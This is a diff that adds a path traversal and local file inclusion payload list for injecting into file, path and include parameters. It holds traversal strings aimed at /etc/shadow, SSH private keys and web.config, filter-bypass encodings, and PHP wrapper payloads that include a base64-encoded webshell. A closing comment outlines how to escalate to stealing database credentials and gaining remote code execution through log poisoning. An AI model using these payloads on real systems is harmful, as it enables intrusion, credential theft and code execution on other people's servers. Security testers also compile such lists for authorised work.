@@ -1,0 +1,48 @@
+# Path traversal / Local File Inclusion. Inject into file/path/template/include params.
+
+## --- Unix target files ---
+../../../../../../etc/passwd
+../../../../../../etc/hosts
+../../../../../../etc/shadow
+../../../../../../proc/self/environ          # may contain secrets
+../../../../../../proc/self/cmdline
+../../../../../../var/log/apache2/access.log # log poisoning -> RCE
+../../../../../../root/.bash_history
+../../../../../../home/USER/.ssh/id_rsa
+
+## --- Windows target files ---
+..\..\..\..\..\windows\win.ini
+..\..\..\..\..\windows\system32\drivers\etc\hosts
+..\..\..\..\..\boot.ini
+..\..\..\..\..\inetpub\wwwroot\web.config
+
+## --- Depth / absolute ---
+/etc/passwd
+....//....//....//etc/passwd
+../../../../../../../../../../etc/passwd
+
+## --- Encoding bypasses ---
+..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252fetc%252fpasswd          # double url-encode
+%252e%252e%252f
+..%c0%af..%c0%afetc%c0%afpasswd              # overlong UTF-8
+..%ef%bc%8f..%ef%bc%8f                        # unicode slash
+..%5c..%5cwindows%5cwin.ini                   # encoded backslash (Windows)
+
+## --- Null byte / extension strip (older stacks) ---
+../../../../etc/passwd%00
+../../../../etc/passwd%00.png
+../../../../etc/passwd%2500
+
+## --- PHP wrappers (LFI -> source read / RCE) ---
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=string.rot13/resource=index.php
+php://filter/convert.base64-encode/resource=../config.php
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+     # ?c=id
+expect://id
+php://input                                   # with POST body: <?php system('id');?>
+zip://shell.jpg%23shell.php
+
+# Escalation ideas: read app source/config -> find DB creds; poison logs or
+# /proc/self/environ (User-Agent) then include it -> RCE.
